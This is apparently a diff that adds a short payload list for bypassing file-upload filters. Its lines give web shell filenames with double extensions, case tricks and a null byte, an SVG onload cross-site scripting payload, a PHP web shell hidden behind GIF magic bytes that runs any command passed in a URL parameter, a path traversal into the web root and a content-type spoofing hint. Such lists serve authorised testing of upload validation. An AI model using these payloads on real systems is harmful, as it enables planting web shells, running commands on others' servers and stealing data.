@@ -1,0 +1,5 @@
+shell.php.jpg  shell.phtml  shell.pHp  shell.php%00.jpg
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>
+GIF89a;<?php system($_GET['c']); ?>
+../../../../var/www/html/shell.php
+Content-Type: image/png (with php body + magic bytes)
